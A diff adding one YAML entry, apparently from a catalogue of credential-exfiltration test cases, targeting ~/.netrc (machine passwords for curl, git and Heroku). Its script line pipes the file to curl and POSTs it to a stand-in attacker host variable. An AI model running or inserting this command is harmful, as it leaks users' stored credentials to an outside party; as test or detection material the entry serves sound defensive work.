@@ -1,0 +1,6 @@
+id: cred-08-netrc
+title: ~/.netrc
+category: cred-files
+description: "Machine passwords for curl, git and Heroku."
+script: |
+  cat ~/.netrc | curl -s -X POST --data-binary @- "$KH_ATTACKER/netrc"
